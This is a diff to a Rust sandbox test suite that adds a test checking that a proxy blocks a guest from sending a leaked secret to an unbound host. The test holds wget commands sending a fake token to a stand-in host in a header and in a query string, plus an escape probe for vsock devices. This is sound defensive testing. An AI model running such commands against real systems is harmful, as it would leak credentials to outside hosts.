@@ -7,6 +7,8 @@
 
 use std::ffi::OsString;
 
+use redan::fake_upstream::FakeUpstream;
+
 use super::{AuditEvent, Sandbox};
 
 /// The last line every attempt prints, so it's clear the script ran to the
@@ -170,5 +172,37 @@ fn guest_has_no_vsock_device() {
         "grep -l 0x0013 /sys/bus/virtio/devices/*/device && echo ESCAPED: vsock device; \
          ls /sys/bus/virtio/devices/ | grep -q virtio || echo ESCAPED: no virtio devices to check",
         &[],
+    );
+}
+
+/// The guest only gets placeholders, but if a real value ever leaked into
+/// it, the proxy refuses to send that value to any host its secret isn't
+/// bound to.
+#[test]
+fn guest_cannot_send_a_real_secret_to_another_host() {
+    let sandbox = Sandbox::new("test");
+    let upstream = FakeUpstream::start(&["api.fake.test", "other.fake.test"]).unwrap();
+    let env = upstream.env(&sandbox.path("home")).unwrap();
+
+    let events = sandbox.attempt(
+        &[
+            "--secret",
+            "TOKEN=e2e-leaked-9c1d:api.fake.test",
+            "--allow-host",
+            "other.fake.test",
+        ],
+        "wget -q -O /dev/null --header X-Token:e2e-leaked-9c1d https://other.fake.test/ \
+           && echo ESCAPED: real value sent in a header; \
+         wget -q -O /dev/null https://other.fake.test/?t=e2e-leaked-9c1d \
+           && echo ESCAPED: real value sent in the query",
+        &env,
+    );
+
+    assert!(upstream.requests_for("other.fake.test").is_empty());
+    assert!(
+        events
+            .iter()
+            .any(|e| e.event == "reject" && e.reason == "secret_for_other_host"),
+        "{events:?}"
     );
 }
